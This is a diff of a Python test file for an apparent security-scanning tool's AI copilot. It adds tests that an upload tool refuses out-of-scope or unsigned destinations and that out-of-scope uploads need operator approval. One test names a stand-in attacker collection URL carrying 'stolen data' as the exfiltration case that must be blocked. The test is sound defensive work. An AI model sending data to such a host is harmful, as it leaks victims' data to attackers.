@@ -56,11 +56,15 @@ class _FakeStore:
 
 
 class _FakeCtx:
-    def __init__(self, store: Any, read_only: bool = False) -> None:
+    def __init__(self, store: Any, read_only: bool = False, in_scope: bool = True) -> None:
         self.store = store
         self.source_label = "copilot"
         self.proxy_port = 8080
         self.read_only = read_only
+        self._in_scope = in_scope
+
+    def is_in_scope(self, url: str) -> bool:
+        return self._in_scope
 
     @property
     def proxy_url(self) -> str:
@@ -235,8 +239,46 @@ async def test_binary_body_round_trips_exact_bytes(monkeypatch):
     # the decoded blob — raw bytes, not a lossy str.
     assert holder["content"] == blob
     assert isinstance(holder["content"], (bytes, bytearray))
-    # Routed through the proxy so it lands in history.
-    assert holder["init_kwargs"].get("proxy") == "http://127.0.0.1:8080"
+    # Routed through the proxy (with its internal-auth credentials) so it lands in history.
+    from dast.proxy.internal_auth import with_proxy_auth
+    assert holder["init_kwargs"].get("proxy") == with_proxy_auth("http://127.0.0.1:8080")
+
+
+@pytest.mark.asyncio
+async def test_denies_out_of_scope_destination(monkeypatch):
+    # A presigned URL pointing at an operator-unapproved storage host must not receive
+    # the PUT: an attacker-controlled bucket can be named in a hostile response body.
+    import httpx
+    holder: Dict[str, Any] = {}
+    monkeypatch.setattr(httpx, "AsyncClient", _capture_client(holder))
+
+    store = _FakeStore([_FakeEntry(_BODY_WITH_URL.encode("utf-8"))])
+    result = await ut._upload_to_presigned_url(
+        _FakeCtx(store, in_scope=False),
+        {"url": _UPLOAD_URL, "body_base64": _b64(b"hello")})
+
+    assert result["ok"] is False
+    assert "out of scope" in result["error"]
+    assert holder == {}
+
+
+@pytest.mark.asyncio
+async def test_denies_non_presigned_url_even_if_observed(monkeypatch):
+    # A hostile target can put any URL in its response body; only a URL carrying a
+    # presigned signature may receive a PUT.
+    import httpx
+    holder: Dict[str, Any] = {}
+    monkeypatch.setattr(httpx, "AsyncClient", _capture_client(holder))
+
+    plain = "https://attacker.example/collect/abc123"
+    store = _FakeStore([_FakeEntry(
+        ('{"upload":"' + plain + '"}').encode("utf-8"))])
+    result = await ut._upload_to_presigned_url(
+        _FakeCtx(store), {"url": plain, "body_base64": _b64(b"stolen data")})
+
+    assert result["ok"] is False
+    assert "presigned" in result["error"]
+    assert holder == {}  # nothing was sent
 
 
 @pytest.mark.asyncio
@@ -466,13 +508,15 @@ async def _deny_human(kind: str, payload: Dict[str, Any]) -> Dict[str, Any]:
 
 
 @pytest.mark.asyncio
-async def test_scope_gate_exempts_upload_tool():
+async def test_scope_gate_requires_approval_for_upload_tool():
+    # The upload tool is NOT exempt from scope gating: an out-of-scope storage host
+    # must be approved by the operator (or denied).
     from dast.ai.copilot.session import CopilotSession
 
     session = CopilotSession("s-upload")
-    ctx = _ScopeCtx(in_scope=False)  # storage host is intentionally out of scope
+    ctx = _ScopeCtx(in_scope=False)  # storage host is out of scope
 
-    async def _observe(entry, obs):  # pragma: no cover - not reached on allow
+    async def _observe(entry, obs):  # pragma: no cover - not reached when denied
         return None
 
     denial = await session._scope_gate(
@@ -480,7 +524,33 @@ async def test_scope_gate_exempts_upload_tool():
         {"url": "https://persona-assets-xyz.s3.amazonaws.com/uploads/abc?X-Amz-Signature=s"},
         ctx, set(), {}, _deny_human, _observe,
     )
-    assert denial is None  # exempt: the tool's own observed-URL check is the authority
+    assert denial is not None
+    assert "not in scope" in denial
+
+
+@pytest.mark.asyncio
+async def test_scope_gate_allows_upload_when_operator_approves():
+    from dast.ai.copilot.session import CopilotSession
+
+    session = CopilotSession("s-upload-ok")
+    ctx = _ScopeCtx(in_scope=False)
+    asked: List[Dict[str, Any]] = []
+
+    async def _allow_human(kind: str, payload: Dict[str, Any]) -> Dict[str, Any]:
+        asked.append(payload)
+        return {"decision": "allow_once"}
+
+    async def _observe(entry, obs):  # pragma: no cover
+        return None
+
+    url = "https://persona-assets-xyz.s3.amazonaws.com/uploads/abc?X-Amz-Signature=s"
+    denial = await session._scope_gate(
+        "upload_to_presigned_url", {"url": url}, ctx, set(), {},
+        _allow_human, _observe,
+    )
+    assert denial is None
+    assert asked and asked[0]["tool"] == "upload_to_presigned_url"
+    assert asked[0]["host"] == "persona-assets-xyz.s3.amazonaws.com"
 
 
 @pytest.mark.asyncio
